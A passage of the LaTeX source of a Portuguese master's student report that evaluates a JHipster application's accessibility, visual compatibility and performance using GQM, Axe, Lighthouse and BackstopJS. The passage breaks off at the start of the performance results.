@@ -1,0 +1,1329 @@
+% !TEX TS-program = pdflatex
+% !TEX encoding = UTF-8 Unicode 
+\documentclass[a4paper,11pt,openright,BCOR=15mm]{scrbook}
+
+\usepackage[onehalfspacing]{setspace}    %   
+\usepackage[utf8]{inputenc}
+\usepackage[portuges,english]{babel}     
+\usepackage[square,numbers]{natbib}
+\usepackage{graphicx}               
+\usepackage[pdftex]{hyperref}
+\usepackage[T1]{fontenc}          
+\usepackage{pdfpages}         
+\usepackage{lettrine}    
+\usepackage{booktabs}  
+\usepackage{scrhack}   
+\usepackage{scrlayer-scrpage}
+\usepackage{ulem} % for underline
+\usepackage{xcolor}
+\usepackage{float} % for figure placement
+\definecolor{cinza1}{RGB}{200,200,200}
+\definecolor{cinza2}{RGB}{70,70,70}
+\usepackage{vhistory}	%% para versoes....
+\newcommand\ChapterFont{}      % usar o tipo de letra normal
+\newcommand\SectionFont{}
+\pagestyle{scrheadings}
+\ifoot[]{\raisebox{-32pt}{\includegraphics[width=0.15\textwidth]{../../shared/logos/logoisep}}}
+\ofoot[]{\raisebox{-22pt}{\includegraphics[width=0.10\textwidth]{../../shared/logos/logo_DEI_big_transparente}}}
+\cfoot[\pagemark]{\pagemark}
+\automark[section]{chapter}
+\usepackage{blindtext}   % \texto para demos 
+\usepackage{listings}   %  para listagens com diferentes tipos de letra
+\usepackage{fancyvrb}  %  para listagens de codigo 
+\usepackage{placeins}  % para controlo de floats
+
+\lstset{
+  basicstyle=\ttfamily\small,
+  breaklines=true,
+  frame=single,
+  numbers=left,
+  numberstyle=\tiny\color{gray},
+  tabsize=2,
+  showstringspaces=false
+} 
+
+% Define JavaScript language for listings
+\lstdefinelanguage{JavaScript}{
+  keywords={break, case, catch, continue, debugger, default, delete, 
+  do, else, finally, for, function, if, in, instanceof, new, return, 
+  switch, this, throw, try, typeof, var, void, while, with, let, const},
+  keywordstyle=\color{blue}\bfseries,
+  ndkeywords={class, export, boolean, throw, implements, import, this},
+  ndkeywordstyle=\color{darkgray}\bfseries,
+  identifierstyle=\color{black},
+  sensitive=false,
+  comment=[l]{//},
+  morecomment=[s]{/*}{*/},
+  commentstyle=\color{gray}\ttfamily,
+  stringstyle=\color{red}\ttfamily,
+  morestring=[b]',
+  morestring=[b]"
+}
+%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%
+\usepackage[mono=false]{libertine}
+%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%%
+
+\begin{document}
+
+\selectlanguage{portugues}
+\frontmatter
+
+\titlehead{\includegraphics[scale=0.2]{../../shared/figs/logoisep}
+	\hfill \includegraphics[scale=0.115]{../../shared/logos/logo_DEI_big_transparente}
+}
+
+\title{Project (Second Part) \\ \underline{Indivual report}
+}
+\subtitle{QSOFT}
+
+\author{Master in Informatics Engineering - 2025/2026}
+
+
+\publishers
+{
+	Gabriel Proença 1250516\\    \texttt{Version \vhCurrentVersion, \vhCurrentDate}\\
+}
+
+
+
+
+\date{Porto, \today}
+
+
+\maketitle
+
+
+% Start of the revision history table
+\begin{versionhistory}
+	\vhEntry{1}{2025-11-19}{Proenca1250516}{Versão inicial}
+	\vhEntry{2}{2025-11-26}{Proenca1250516}{Estruturação dos capítulos}
+	\vhEntry{3}{2025-11-26}{Proenca1250516}{Melhorias ARIA concluídas}
+	\vhEntry{4}{2025-11-28}{Proenca1250516}{Capítulo de Acessibilidade concluído}
+	\vhEntry{5}{2025-11-28}{Proenca1250516}{Capítulo de Compatibilidade Visual concluído}
+	\vhEntry{6}{2025-11-29}{Proenca1250516}{Capítulo de Desempenho concluído}
+	\vhEntry{7}{2025-11-30}{Proenca1250516}{Capítulo de Segurança adicionado e concluído}
+	\vhEntry{8}{2025-11-30}{Proenca1250516}{Capítulo de Conclusões adicionado}
+	\vhEntry{9}{2025-12-02}{Proenca1250516}{Atualização de dependências e melhoria de acessibilidade do login modal}
+	\vhEntry{10}{2025-12-03}{Proenca1250516}{Adição de geração SBOM e comandos de verificação para análise de segurança}
+	\vhEntry{11}{2025-12-04}{Proenca1250516}{Remoção de scripts generate-final-evidence.ps1 e verification-commands.ps1}
+	\vhEntry{12}{2025-12-04}{Proenca1250516}{Implementação de declarações de acessibilidade para páginas Login e Settings}
+	\vhEntry{13}{2025-12-04}{Proenca1250516}{Atualização do relatório com análises de acessibilidade, desempenho e segurança. Adição de Conclusão e Introdução}
+	\vhEntry{14}{2025-12-05}{Proenca1250516}{Análise detalhada de vulnerabilidades OWASP ZAP e integração com capítulo de Segurança}
+\end{versionhistory}
+
+\cleardoublepage
+
+
+\tableofcontents
+
+\addcontentsline{toc}{chapter}{Lista de Figuras}
+\listoffigures
+
+\addcontentsline{toc}{chapter}{Lista de Tabelas}
+\listoftables
+
+\addcontentsline{toc}{chapter}{Lista de Listagens}
+\lstlistoflistings
+
+\chapter*{Declaração de Integridade}
+\addcontentsline{toc}{chapter}{Declaração de Integridade}
+Eu, abaixo assinado, declaro que realizei este trabalho académico com integridade.\newline
+
+Não plagiei nem apliquei qualquer forma de uso indevido de informações ou falsificação de resultados ao longo do processo de elaboração deste trabalho.\newline
+
+Portanto, o trabalho apresentado neste documento é original e de minha autoria, não tendo sido utilizado previamente para qualquer outro propósito que não esteja explicitamente reconhecido. O documento explica como as ferramentas de IA foram utilizadas e para que fim.\newline
+
+Declaro ainda que cumpri integralmente o Código de Conduta Ética do P.PORTO.\newline
+
+ISEP, Porto, 4 de Dezembro de 2025
+
+
+% \listoftables 
+
+\mainmatter
+
+%% =================================
+\chapter{Introdução}
+
+O desenvolvimento de sistemas de software de larga escala exige uma análise rigorosa das soluções tecnológicas existentes, de forma a garantir que estas conseguem responder adequadamente às necessidades funcionais e não funcionais de um projeto. No âmbito do projeto P, uma iniciativa de maior dimensão e complexidade, duas equipas de trabalho (T1 e T2) foram incumbidas de avaliar alternativas tecnológicas que pudessem servir de base à sua implementação.
+
+A equipa T1 foi responsável pela primeira fase da análise, onde avaliou o projeto P1 (solução já existente), com o objetivo de determinar se partes da sua arquitetura e funcionalidades poderiam ser reaproveitadas. No entanto, foi identificado que o projeto P teria um alcance substancialmente mais amplo, incorporando funcionalidades adicionais que constituiriam o núcleo central da aplicação. Assim, concluiu-se que a reutilização de P1 apenas permitiria cobrir uma pequena fração das necessidades do projeto final.
+
+Em paralelo, a equipa T2 foi responsável por avaliar o projeto P2, uma aplicação monolítica gerada a partir do JHipster~\cite{JHipsterTech2025}, englobando tanto o \textit{backend} como o \textit{frontend}. Esta solução funciona como um ponto de partida configurável, podendo ser personalizada e expandida de acordo com requisitos específicos, caso se considere adequada para servir como base tecnológica do projeto P. Embora as duas equipas tenham recebido conjuntos de funcionalidades importantes (SF) a analisar, estes conjuntos não eram totalmente coincidentes, refletindo diferenças no foco e no papel de cada solução candidata.
+
+A avaliação conduzida nesta segunda parte do trabalho incide especificamente sobre o projeto P2, tendo como objetivo determinar se a sua estrutura, tecnologias e características iniciais são adequadas para sustentar o desenvolvimento futuro do projeto P. Para isso, analisam-se quatro atributos de qualidade fundamentais, utilizando a metodologia \textbf{\textit{Goal Question Metric} (GQM)}~\cite{BasiliGQM1994}:
+
+\begin{itemize}
+	\item \textbf{Acessibilidade (\textit{Accessibility})} --- avalia se a interface gerada pelo projeto P2 cumpre as boas práticas de usabilidade universal, garantindo que utilizadores com diferentes necessidades (por exemplo, limitações visuais, motoras ou cognitivas) conseguem navegar, perceber e interagir com o sistema sem barreiras significativas. A análise segue as diretrizes WCAG 2.2~\cite{WebContentAccessibility} e os requisitos do Decreto-Lei n.º 83/2018~\cite{DecretoLei832018}.
+	\item \textbf{Compatibilidade Visual (\textit{Visual Compatibility})} --- verifica se o \textit{front-end} do P2 mantém consistência visual e comportamental quando executado em diferentes navegadores, dispositivos, resoluções e tamanhos de ecrã, assegurando uma experiência uniforme após futuras personalizações.
+	\item \textbf{Desempenho (\textit{Performance})} --- analisa o tempo de resposta, a utilização de recursos e o comportamento do monólito JHipster sob cargas variáveis, avaliando se a arquitetura base do P2 suporta de forma eficiente a expansão funcional prevista para o projeto P. A análise é orientada pelo modelo RAIL~\cite{MeasurePerformanceRAIL} e pelas métricas Core Web Vitals~\cite{WebVitals}.
+	\item \textbf{Segurança (\textit{Security})} --- examina os mecanismos de autenticação, autorização, proteção de dados e resistência a vulnerabilidades comuns presentes no P2, garantindo que o sistema possui uma base suficientemente robusta para ser adaptado e exposto em ambiente de produção. A análise segue a metodologia OWASP Top Ten~\cite{OWASPTop10}.
+\end{itemize}
+
+Esta avaliação permitirá determinar se o P2 constitui um ponto de partida viável para o desenvolvimento do projeto P, identificando tanto as suas forças como limitações técnicas, e contribuindo assim para uma decisão informada sobre a sua adoção.
+
+Todos os artefactos gerados para apoiar a análise mencionada podem ser encontrados na pasta \url{Part2/documentation/GabrielProenca1250516}.
+
+
+%% =================================
+\chapter{Acessibilidade}
+
+\section{Visão geral}
+Para esta análise, a página alvo foi a \textbf{Login Page} (ficheiro: \texttt{login.tsx}).  
+Objetivo: garantir conformidade com as WCAG 2.2 (A/AA), aplicar melhorias WAI‑ARIA e publicar uma declaração de acessibilidade específica do domínio.
+
+Questões de avaliação:
+\begin{itemize}
+    \item \textbf{A1:} A Login Page cumpre a conformidade WCAG 2.2 (A/AA)?
+    \item \textbf{A2:} Que melhorias WAI‑ARIA foram implementadas e como foram validadas?
+    \item \textbf{A3:} Existe declaração de acessibilidade específica do domínio e está completa?
+\end{itemize}
+
+Métricas utilizadas:
+\begin{itemize}
+    \item \textbf{M1 — Contagem de violações WCAG por nível (A/AA/AAA):} objetivo 0 A, $\leq$ 5 AA.
+    \item \textbf{M2 — Melhorias ARIA implementadas:} presença e validação (Axe/Lighthouse/WAVE).
+    \item \textbf{M3 — Declaração de Acessibilidade:} publicadas em \url{<host>/login/accessibility/} e em \url{<host>/account/settings/accessibility}, onde incluem os requisitos do Decreto‑Lei n.º 83/2018.
+\end{itemize}
+
+\section{Violações WCAG}
+A análise automática com Axe DevTools identificou a regra \textit{"Ensure every form element has a label"} associada ao checkbox \texttt{#rememberMe}. O problema foi documentado e registado para correção no componente \texttt{login-modal.tsx}.
+
+\begin{table}[H]
+    \centering
+    \footnotesize
+    \begin{tabular}{p{2.2cm} p{3.5cm} p{1.2cm} p{1.0cm} p{2.0cm} p{3.0cm}}
+        \toprule
+        \textbf{Regra} & \textbf{Descrição} & \textbf{Impacto} & \textbf{Ocorr.} & \textbf{Nível} & \textbf{Selector} \\
+        \midrule
+        form-control-label & Garantir que cada elemento de formulário tem um rótulo associado & sério & 1 & WCAG 2.1 A & \texttt{input\#rememberMe} \\
+        \bottomrule
+    \end{tabular}
+    \caption{Resumo das violações WCAG relevantes (Login Page)}
+    \label{tab:wcag-violations-login}
+\end{table}
+
+Recomendação inicial: associar um rótulo ao elemento \texttt{input#rememberMe} (ex.: \texttt{<label for="rememberMe">Lembrar sessão</label>}) ou adicionar \texttt{aria-label}/\texttt{aria-labelledby} válido se o rótulo visual não estiver presente.
+
+\section{Correção da violação WCAG}
+A correção aplicada em \texttt{login-modal.tsx} consistiu em associar explicitamente o rótulo ao checkbox \texttt{rememberMe}, registar o controlo com \texttt{react-hook-form} e adicionar landmarks/atributos ARIA relevantes no formulário.
+
+\begin{figure}[H]
+    \centering
+    \scriptsize
+    \begin{lstlisting}[language=JavaScript, caption={Correção aplicada ao checkbox \texttt{rememberMe} em \texttt{login-modal.tsx}}, label={code:aria-login-modal}]
+// Trecho reduzido mostrando apenas a alteração aplicada ao rememberMe
+<Form onSubmit={handleLoginSubmit} role="form" aria-labelledby="login-title">
+  ...
+  <FormGroup check>
+    <Input
+      type="checkbox"
+      name="rememberMe"
+      id="rememberMe"
+      className="form-check-input"
+      aria-label={translate('login.form.rememberme') as string}
+      {...register('rememberMe')}
+    />
+    <Label for="rememberMe" className="form-check-label">
+      <Translate contentKey="login.form.rememberme">Remember me</Translate>
+    </Label>
+  </FormGroup>
+  ...
+</Form>
+    \end{lstlisting}
+\end{figure}
+
+Notas técnicas:
+\begin{itemize}
+    \item O formulário foi envolvido com \texttt{role="form"} e \texttt{aria-labelledby} apontando para o título do formulário.
+    \item O checkbox \texttt{rememberMe} passou a ter \texttt{id="rememberMe"} e um \texttt{<label for="rememberMe">} associado.
+    \item O campo é registado com \texttt{{...register('rememberMe')}} (react-hook-form) para manter a lógica de submissão.
+    \item Mensagens de erro usam \texttt{role="alert"} para anúncio assertivo por leitores de ecrã.
+\end{itemize}
+
+Validação realizada:
+\begin{itemize}
+    \item Axe DevTools: revalidação para confirmar a remoção das violações e detectar novas issues.
+    \item Lighthouse (Chrome DevTools): comparação de score de acessibilidade antes/depois (M2).
+    \item WAVE: verificação visual dos landmarks e atributos ARIA pelo relatório da extensão.
+    \item Testes manuais com leitor de ecrã (ex.: NVDA/VoiceOver) e navegação apenas com teclado.
+\end{itemize}
+
+Resultados de validação (resumo):
+\begin{itemize}
+    \item Reexecutado Axe DevTools: a violação "Ensure every form element has a label" associada a \texttt{input#rememberMe} foi eliminada.
+    \item Reexecutado Lighthouse (Chrome DevTools) e WAVE; os validadores identificaram os atributos ARIA adicionados.
+    \item Evidências em anexo (Lighthouse JSON): os ficheiros com o sufixo \_1 representam os resultados antes da correção e os com o sufixo \_2 representam os resultados após a correção:
+      \begin{itemize}
+        \item Antes (1): \texttt{localhost_8080-20251201T172213_1_desktop.json} (desktop),
+        
+        \texttt{localhost_8080-20251201T172249_1_mobile.json} (mobile)
+        \item Depois (2): \texttt{localhost_8080-20251201T172501_2_desktop.json} (desktop),
+        
+        \texttt{localhost_8080-20251201T172427_2_mobile.json} (mobile)
+      \end{itemize}
+    \item Resultado objetivo: a violação reportada deixou de aparecer em Axe e os scores de acessibilidade melhoraram entre os relatórios 1 (antes) e 2 (depois).
+    \item Alterações observadas (resumo breve):
+      \begin{itemize}
+        \item Axe: o aviso relativo ao rótulo do checkbox \texttt{#rememberMe} deixou de ser reportado.
+        \item Lighthouse — accessibility score: Desktop 0.89 (antes) \(\rightarrow\) 0.93 (depois); Mobile 0.85 (antes) \(\rightarrow\) 0.89 (depois).
+        \item Lighthouse — audit \texttt{label}: passou de falha para OK nas execuções depois da correção.
+      \end{itemize}
+\end{itemize}
+
+\section{Declaração de Acessibilidade}
+\paragraph{}
+Foram criadas declarações de acessibilidade para os domínios Login e Settings da aplicação, em conformidade com o Decreto-Lei n.º 83/2018, de 19 de outubro de 2018, que transpõe a Diretiva (UE) 2016/2102 do Parlamento Europeu e do Conselho relativa à acessibilidade dos sítios web e das aplicações móveis.
+
+\subsection{Declaração de Acessibilidade — Login}
+A declaração de acessibilidade para o domínio Login foi criada e está disponível em \url{<host>/login/accessibility}
+
+Esta declaração inclui:
+\begin{itemize}
+    \item \textbf{Compromisso de acessibilidade:} âmbito e compromisso para a Login Page;
+    \item \textbf{Estado de conformidade:} parcialmente conforme com WCAG 2.2 nível AA — violação de nível A corrigida, questões de nível AA (contraste em mobile) em análise;
+    \item \textbf{Padrões aplicados:} WCAG 2.2 (critérios 1.3.1, 1.3.5, 2.4.6, 3.3.2, 4.1.2, 4.1.3), WAI-ARIA 1.2;
+    \item \textbf{Recursos implementados:} formulário com \texttt{role="form"} e \texttt{aria-labelledby}, campos com etiquetas programáticas, checkbox corrigido com \texttt{id} + \texttt{<Label>}, mensagens de erro com \texttt{role="alert"};
+    \item \textbf{Metodologia de avaliação:} Axe DevTools, Lighthouse, WAVE, testes manuais com leitores de ecrã (NVDA, VoiceOver);
+    \item \textbf{Contactos e procedimento de reclamação:} email, telefone, prazo de resposta, e ligação à AMA conforme Decreto-Lei n.º 83/2018.
+\end{itemize}
+
+\subsection{Declaração de Acessibilidade — Settings}
+A declaração de acessibilidade para o domínio Settings foi criada e está disponível em \url{<host>/account/settings/accessibility}
+
+Esta declaração inclui:
+\begin{itemize}
+    \item \textbf{Compromisso de acessibilidade:} âmbito e compromisso para a Settings Page;
+    \item \textbf{Estado de conformidade:} parcialmente conforme com WCAG 2.2 nível AA;
+    \item \textbf{Padrões aplicados:} WCAG 2.2 (critérios 1.3.1, 1.3.5, 2.4.6, 3.3.1, 3.3.2, 4.1.2, 4.1.3), WAI-ARIA 1.2;
+    \item \textbf{Recursos implementados:} campos com ValidatedField (etiquetas programáticas), IDs únicos, validação integrada com mensagens descritivas, feedback de sucesso via toast;
+    \item \textbf{Metodologia de avaliação:} Axe DevTools, Lighthouse, WAVE, testes manuais com leitores de ecrã;
+    \item \textbf{Contactos e procedimento de reclamação:} email, telefone, prazo de resposta, e ligação à AMA conforme Decreto-Lei n.º 83/2018.
+\end{itemize}
+
+
+\section{Conclusão}
+\paragraph{}
+A auditoria automática identificou e corrigiu uma violação WCAG na Login Page (campo sem rótulo para \texttt{#rememberMe}). A correção aplicada no componente \texttt{login-modal.tsx} consistiu em associar um \texttt{<label>} explícito ao checkbox, registar o campo com \texttt{react-hook-form} e adicionar atributos WAI‑ARIA relevantes (\texttt{role="form"}, \texttt{aria-labelledby}, \texttt{role="alert"} para mensagens de erro). Reexecução das ferramentas automáticas confirmou a remoção da violação de rótulo; Lighthouse e WAVE reconheceram os atributos adicionados e os scores de acessibilidade melhoraram (Desktop: 0.89 \(\rightarrow\) 0.93; Mobile: 0.85 \(\rightarrow\) 0.89). Relatórios em \texttt{Part2/documentation/GabrielProenca1250516/toolsReports} servem de evidência.
+
+GQM — Respostas e Métricas (sumário):
+\begin{itemize}
+    \item \textbf{A1:} A Login Page cumpre parcialmente a conformidade WCAG 2.2 (A/AA) de forma automática: a violação de nível A detetada foi corrigida e passou a não ser reportada por Axe; no entanto persistem algumas questões de nível AA identificadas por Lighthouse (ex.: contraste em mobile). Recomenda‑se validação manual com leitores de ecrã para confirmação final.
+    \item \textbf{A2:} Melhorias WAI‑ARIA implementadas: \texttt{role="form"}, \texttt{aria-labelledby} no formulário, \texttt{id} + \texttt{<label>} e \texttt{aria-label} no \texttt{rememberMe}, e \texttt{role="alert"} nas mensagens de erro. Validação: Axe (remoção da violação de label), Lighthouse e WAVE (atributos ARIA reconhecidos); testes manuais com leitores de ecrã recomendados.
+    \item \textbf{A3:} A declaração de acessibilidade específica do domínio Login foi publicada em \texttt{<host>/login/accessibility/} (\texttt{login-accessibility.tsx}) e contém âmbito, nível de conformidade atual, técnicas e métodos de avaliação, e contactos para reporte, cumprindo os requisitos do Decreto‑Lei n.º 83/2018.
+    \item \textbf{M1 — Contagem de violações WCAG por nível:} objetivo 0 A, \(\leq\) 5 AA.
+      \begin{itemize}
+        \item Antes: A = 1 (input \texttt{#rememberMe}), AA = 1 (contraste mobile).
+        \item Depois: A = 0 (corrigido), AA = 1 (contraste mobile permanece).
+        \item Estado: limite A cumprido; AA dentro do objetivo (\(\leq\) 5) mas com pontos a resolver.
+      \end{itemize}
+    \item \textbf{M2 — Melhorias ARIA implementadas:} presença e validação (Axe/Lighthouse/WAVE).
+      \begin{itemize}
+        \item Resultado: atributos ARIA adicionados e validados automaticamente; Axe comprova a remoção do erro de label.
+      \end{itemize}
+    \item \textbf{M3 — Declaração de Acessibilidade:} publicada e completa.
+      \begin{itemize}
+        \item Estado: publicada em \texttt{<host>/login/accessibility/}, descreve âmbito, técnicas, estado atual e contactos; cumpre requisitos do Decreto‑Lei n.º 83/2018.
+      \end{itemize}
+\end{itemize}
+
+
+%% =================================	
+
+\chapter{Compatibilidade Visual}
+
+\section{Visão Geral}
+\paragraph{}
+A análise de compatibilidade visual centrou-se em garantir a renderização consistente das páginas \textbf{Login} e \textbf{Settings} em diferentes browsers (Chromium e Firefox) e dispositivos (desktop e mobile). A ferramenta utilizada foi o BackstopJS \cite{GarrisBackstopJSCatch} para testes automatizados de regressão visual. Os artefactos (referência e testes) foram gerados em: \texttt{Part2/project/backstop_data/}.
+
+\paragraph{}
+Objetivo: Verificar que a interface das páginas analisadas é consistente entre os browsers/dispositivos especificados.\\
+Questões:
+\begin{itemize}
+  \item \textbf{B1:} As páginas \texttt{Login} e \texttt{Settings} rendem de forma consistente entre browsers e dispositivos?
+  \item \textbf{B2:} Que regressões visuais, ou problemas de overflow/clipping, foram detectados?
+  \item \textbf{B3:} As discrepâncias são reproduzíveis e explicáveis?
+\end{itemize}
+Métricas:
+\begin{itemize}
+  \item \textbf{Pixel Difference (mismatch)}: limiar definido ≤ 0.5\%
+  \item \textbf{Regressões CSS/Layout}: 0 críticas
+  \item \textbf{Cobertura Browser/Device}: Chromium (desktop/mobile) e Firefox (desktop/mobile)
+  \item \textbf{Overflow/Clipping}: 0 críticas
+\end{itemize}
+
+\section{Condições de Teste e Execução}
+\begin{itemize}
+  \item Ambiente: testes locais com a aplicação a correr em \texttt{http://localhost:8080/}.
+  \item Browsers: Chromium (Puppeteer/Headless Chromium) e Firefox (Playwright / puppeteer-firefox).
+  \item Dispositivos: desktop (1366x768) e mobile (375x667).
+  \item Comandos principais:
+    \begin{itemize}
+      \item Gerar referências: \texttt{npx backstop reference --config backstop.json}
+      \item Executar testes: \texttt{npx backstop test --config backstop.json}
+    \end{itemize}
+  \item Threshold de comparação: \texttt{misMatchThreshold: 0.5}
+  \item Observação de execução: o script de automação \texttt{loginToSettings} apresentou timeout ao aguardar o seletor de username (``\#username, input[name="username"]''). Por isso, as capturas da Settings Page ficaram em modo "best-effort" (sem autenticação). Para capturas autenticadas recomenda-se configurar credenciais válidas ou injetar cookies de sessão.
+\end{itemize}
+
+\section{Diferenças Identificadas}
+\paragraph{}
+BackstopJS foi utilizado para identificar diferenças visuais entre as imagens de referência e as imagens de teste. As verificações cobriram layout, alinhamentos, overflow/clipping, cores e fontes.
+
+Execução e resultado:
+\begin{itemize}
+  \item Data/Hora da execução dos testes: 2025-12-01 18:41:12
+  \item Cenários: 4 (Login — Desktop/Mobile, Settings — Desktop/Mobile)
+  \item Imagens comparadas: 12
+  \item Resultados: 12 Passed, 0 Failed
+  \item Limiar de pixel difference configurado: 0.5\%
+  \item Artefactos: \texttt{Part2/project/backstop_data/} (bitmaps\_reference, bitmaps\_test, html\_report)
+\end{itemize}
+
+Imagens analisadas (exemplos):
+\begin{itemize}
+  \item Login Page — Desktop Chromium: \texttt{backstop_data/bitmaps_reference/localhost_8080-Login_Page_0_document_0_desktop.png}
+  \item Login Page — Desktop Firefox: \texttt{backstop_data/bitmaps_test/20251201-184112/localhost_8080-Login_Page_0_document_0_desktop.png}
+  \item Login Page — Mobile Chromium: \texttt{backstop_data/bitmaps_reference/localhost_8080-Login_Page_0_document_1_mobile.png}
+  \item Login Page — Mobile Firefox: \texttt{backstop_data/bitmaps_test/20251201-184112/localhost_8080-Login_Page_0_document_1_mobile.png}
+  \item Settings Page — Desktop Chromium: \texttt{backstop_data/bitmaps_reference/localhost_8080-Settings_Page_0_document_0_desktop.png}
+  \item Settings Page — Desktop Firefox: \texttt{backstop_data/bitmaps_test/20251201-184112/localhost_8080-Settings_Page_0_document_0_desktop.png}
+  \item Settings Page — Mobile Chromium: \texttt{backstop_data/bitmaps_reference/localhost_8080-Settings_Page_0_document_1_mobile.png}
+  \item Settings Page — Mobile Firefox: \texttt{backstop_data/bitmaps_test/20251201-184112/localhost_8080-Settings_Page_0_document_1_mobile.png}
+\end{itemize}
+
+Observações:
+\begin{itemize}
+  \item Todos os testes passaram dentro do limiar estabelecido (≤0.5\%). Não foram detectadas regressões críticas ou problemas de overflow/clipping que exigissem ação correctiva.
+  \item A ausência de autenticação nos screenshots da Settings Page impede validar a sua renderização autenticada; se essa cobertura for necessária, refazer as referências com login automático ou injeção de cookies.
+  \item Os browsers escolhidos (Chromium/Firefox) cobrem dois motores de renderização diferentes (Blink e Gecko) e representam uma cobertura adequada para a audiência alvo (utilizadores desktop e mobile).
+\end{itemize}
+
+\section{Conclusão — Compatibilidade Visual}
+\paragraph{}
+A análise de compatibilidade visual com BackstopJS avaliou as páginas \textbf{Login} e \textbf{Settings} (desktop e mobile) usando o motor Puppeteer. Os testes foram executados localmente contra a aplicação servida em \texttt{http://localhost:8081/} (com fallback SPA para evitar 404 em rotas). As capturas de referência e testes foram geradas e organizadas na pasta:
+\begin{center}
+\texttt{Part2/documentation/GabrielProenca1250516/toolsReports/backstop/}
+\end{center}
+A execução considerada decorreu em 2025-12-02 21:07:32 (timestamp: 20251202-210732).
+
+Sumário rápido:
+\begin{itemize}
+  \item Cenários: 4 (Login — Desktop/Mobile, Settings — Desktop/Mobile)
+  \item Imagens comparadas: 12
+  \item Resultado: 10 Passed, 2 Failed
+  \item Pixel difference (limiar): 0.5\%
+  \item Regressões CSS/Layout críticas: 0
+  \item Overflow/Clipping críticos: 0
+\end{itemize}
+
+GQM — Respostas:
+\begin{itemize}
+  \item \textbf{B1:} As páginas \texttt{Login} e \texttt{Settings} apresentam renderização consistente em desktop e tablet; porém, em mobile (320×480) surgiram duas diferenças que excedem o limiar, indicando variações pontuais na renderização entre engines (Blink/Gecko).
+  \item \textbf{B2:} Não foram encontradas regressões visuais críticas nem problemas de overflow/clipping nas capturas validadas. Pequenas diferenças não críticas existem (especialmente em mobile) e são justificáveis por diferenças de anti-aliasing/renderização.
+  \item \textbf{B3:} As variações observadas são reproduzíveis e justificáveis. Para validar \textbf{Settings} em estado autenticado, o script \texttt{loginToSettings.js} foi configurado para efetuar login (cookies geridos em \texttt{backstop_data/
+  engine_scripts/cookies.json}); se necessário, reforçar o script com esperas explícitas para maior robustez.
+\end{itemize}
+
+Métricas e valores recolhidos:
+\begin{itemize}
+  \item Pixel Difference (mismatch): limiar definido 0.5\%; 10 comparações dentro do limiar, 2 acima.
+  \item Regressões CSS/Layout: 0 críticas; pequenas diferenças não críticas (mobile).
+  \item Cobertura Browser/Device: testes com Puppeteer cobrindo viewports phone/tablet/desktop.
+  \item Overflow/Clipping: 0 críticas.
+\end{itemize}
+
+Acesso aos ficheiros e reprodução:
+\begin{itemize}
+  \item Relatório HTML: \texttt{Part2/documentation/GabrielProenca1250516/toolsReports/backstop/html_report/index.html}
+  \item Referências e testes: \texttt{.../toolsReports/backstop/bitmaps_reference} e \texttt{.../toolsReports/backstop/bitmaps_test/20251202-210732}
+  \item Configuração Backstop: \texttt{.../toolsReports/backstop/backstop.json}
+  \item Reproduzir localmente:
+    \begin{enumerate}
+      \item Servir a build com SPA fallback:
+      \begin{verbatim}
+cd "Part2/project"
+npx serve -s target/classes/static -l 8081
+      \end{verbatim}
+      \item Gerar referências e testar:
+      \begin{verbatim}
+cd "Part2/project"
+npx backstop reference --config backstop.json
+npx backstop test --config backstop.json
+      \end{verbatim}
+      \item Visualizar relatório:
+      \begin{verbatim}
+cd "Part2/documentation/GabrielProenca1250516/toolsReports/backstop/html_report"
+npx serve -l 3002
+# abrir http://localhost:3002
+      \end{verbatim}
+    \end{enumerate}
+\end{itemize}
+
+
+%% =================================		
+\chapter{Desempenho}
+
+% --- Visão Geral ---
+\section{Visão Geral}
+\paragraph{}
+Para a análise de desempenho, foi selecionada a \textbf{Página de Login}
+como alvo de avaliação, com foco na experiência do utilizador e orientada pelo modelo
+Response, Animation, Idle, and Load (RAIL) \cite{IntroducingRAILUserCentric0000,MeasurePerformanceRAIL},
+que está inerentemente refletido nos Core Web Vitals \cite{WebVitals}.
+Os testes de desempenho foram conduzidos utilizando o Lighthouse \cite{IntroductionLighthouse}.
+
+\paragraph{}
+\textbf{Objetivo:} Avaliar o desempenho percebido pelo utilizador utilizando o modelo RAIL e métricas Core Web Vitals medidas em laboratório.\\
+\textbf{Questões:}
+\begin{itemize}
+    \item \textbf{C1:} Quais são os valores dos Core Web Vitals para a página atribuída?
+    \item \textbf{C2:} A página cumpre as expectativas do modelo RAIL?
+    \item \textbf{C3:} Quais são os principais gargalos de desempenho?
+\end{itemize}
+\textbf{Métricas:}
+\begin{itemize}
+    \item \textbf{LCP}: Bom $\leq 2500$ ms, Fraco $> 4000$ ms
+    \item \textbf{INP}: Bom $\leq 200$ ms, Fraco $> 500$ ms
+    \item \textbf{CLS}: Bom $\leq 0.10$, Fraco $> 0.25$
+    \item \textbf{TBT}: Bom $0$--$150$ ms, Moderado $150$--$350$ ms, Fraco $> 350$ ms
+\end{itemize}
+
+% --- Resultados ---
+\section{Resultados Observados}
+\subsection*{Ambiente de Laboratório}
+\paragraph{}
+Como a aplicação não está implantada e dados reais de produção não estão disponíveis, todas as medições
+de desempenho foram conduzidas utilizando dados de laboratório num ambiente controlado.
+As seguintes condições foram definidas para garantir que os resultados sejam reproduzíveis:
+
+\begin{itemize}
+    \item \textbf{Dispositivo:} Os testes foram realizados num computador de secretária com Windows 11 Home (Build 26200),
+          equipado com um processador AMD Ryzen 5 2600 (3600 MHz), 16 GB de RAM e armazenamento SSD.
+    \item \textbf{Throttling de Rede e CPU:} A aplicação foi acedida via localhost (127.0.0.1)
+          sem latência de rede externa. Para simulação, o Chrome DevTools foi utilizado para aplicar throttling
+          de rede nos perfis ``Desktop'' (sem throttle) e ``Mobile'' (simulação 4G), bem como throttling de CPU.
+          Não foi aplicado cache.
+    \item \textbf{Browser:} Chrome (v142.0.0.0) foi utilizado para todas as medições do Lighthouse e Core Web Vitals.
+    \item \textbf{Dados:} Dados de laboratório foram semeados utilizando os fixtures de teste da aplicação,
+          garantindo registos de amostra consistentes e representativos para a Página de Login.
+    \item \textbf{Interações do Utilizador:} A seguinte sequência foi executada para cada execução de teste:
+          \begin{enumerate}
+              \item Carregar a Página de Login.
+              \item Visualizar o modal de autenticação.
+              \item Navegar entre os campos do formulário utilizando teclado e rato.
+          \end{enumerate}
+\end{itemize}
+
+\subsection*{Resultados}
+\paragraph{}
